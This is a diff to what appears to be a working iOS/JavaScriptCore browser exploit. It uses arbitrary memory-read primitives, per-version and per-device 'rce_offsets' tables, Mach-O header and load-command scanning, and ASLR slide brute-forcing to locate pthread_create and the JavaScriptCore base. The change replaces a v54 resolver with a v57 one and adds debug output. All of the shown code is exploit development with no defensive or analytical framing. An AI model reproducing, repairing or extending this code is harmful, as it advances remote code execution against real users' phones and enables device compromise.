@@ -9307,6 +9307,23 @@ const device_chipset = {
           print('pthread_create_offset: ' + pthread_create_offset[ios_version].hex());
 
           print('pc: ' + pthread_create.hex() + ' got: ' + pthread_create_got.hex());
+          try { print('pc_raw: ' + read64(pthread_create_got).hex()); } catch (e) { print('pc_raw: ERR'); }
+          try { print('got_m8: ' + read64(pthread_create_got - 8n).hex() + ' got_p8: ' + read64(pthread_create_got + 8n).hex()); } catch (e) { print('got_neighbours ERR'); }
+          try {
+            let _p2 = jsc_base + 0x20n;
+            const _n = Number(read32(jsc_base + 0x10n));
+            print('jsc_ncmds=' + _n);
+            for (let i = 0; i < 10; i++) {
+              const cmd = Number(read32(_p2));
+              const size = Number(read32(_p2 + 4n));
+              let nm = '';
+              const off = cmd === 0xd ? 0x18n : 0x8n;
+              for (let c = 0; c < 24; c++) { const ch = Number(read32(_p2 + off + BigInt(c))) & 0xff; if (!ch) break; if (ch >= 32 && ch < 127) nm += String.fromCharCode(ch); }
+              print('  lc[' + i + '] cmd=0x' + cmd.toString(16) + ' size=' + size + ' nm=' + nm);
+              if (size < 8) break;
+              _p2 += BigInt(size);
+            }
+          } catch (e) { print('lc ERR ' + e); }
 
 
 
@@ -9427,7 +9444,7 @@ const device_chipset = {
             return false;
           }
 
-          /* ---- v54: pthread_create -> __LINKEDIT equation resolver ---- */
+                    /* ---- v57: resolve from the confirmed JavaScriptCore base ---- */
           let _brute_slide = null;
           let _hit = 'none';
           const _mkOrder = Object.keys(rce_offsets).sort(function (a, b) {
@@ -9437,40 +9454,28 @@ const device_chipset = {
           });
           let _bestModel = null;
           let _bestSlide = null;
-          let _bestBase = 0n;
-          if (_isPtr(pthread_create)) {
-            const _pg = pthread_create & ~0x3fffn;
-            for (let _i = 0n; _i < 0x400n && !_bestModel; _i++) {
-              const _b = _pg - _i * 0x4000n;
-              if ((_i & 0x3fn) === 0n) print('hdrscan ' + _i + ' ' + _b.hex());
-              let _h = 0n; try { _h = read64(_b); } catch (e) { continue; }
-              if (_h !== 0x100000cfeedfacfn && _h !== 0xfeedfacfn) continue;
-              const _le = _linkeditOf(_b);
-              print('  hdr ' + _b.hex() + ' le ' + _le.hex());
-              if (!_le) continue;
-              for (const _mk of _mkOrder) {
-                const _o = rce_offsets[_mk];
-                if (typeof _o.pthread_linkedit !== 'bigint') continue;
-                const _s = _b - _o.jsc_base;
+          for (const _mk of _mkOrder) {
+            const _o = rce_offsets[_mk];
+            const _s0 = jsc_base - _o.jsc_base;
+            for (let _k = 0n; _k <= 0x10n; _k++) {
+              for (const _s of [_s0 + _k * 0x1000n, _s0 - _k * 0x1000n]) {
                 if ((_s & 0xfffn) !== 0n) continue;
-                if (_o.pthread_linkedit + _s !== _le) continue;
                 if (!_probeSlide(_s, _o)) continue;
-                _bestModel = _mk; _bestSlide = _s; _bestBase = _b;
-                _hit = _mk + '@' + _s.hex();
-                print('CAND ' + _hit + ' le eq ok');
+                print('CAND ' + _mk + ' slide ' + _s.hex() + (_k ? ' d=' + _k : ''));
+                _bestModel = _mk; _bestSlide = _s; _hit = _mk + '@' + _s.hex();
                 break;
               }
+              if (_bestModel) break;
             }
-          } else {
-            print('pthread_create unusable ' + pthread_create.hex());
+            if (_bestModel) break;
           }
           print('brute done hit=' + _hit);
           if (_bestModel) {
             device_model = _bestModel; p_deviceModel = _bestModel;
             _brute_slide = _bestSlide;
-            _best = _bestBase;
+            _best = jsc_base;
           } else {
-            print('resolver failed pc=' + pthread_create.hex());
+            print('resolver failed, jsc=' + jsc_base.hex());
           }
 
 if (!device_model) {
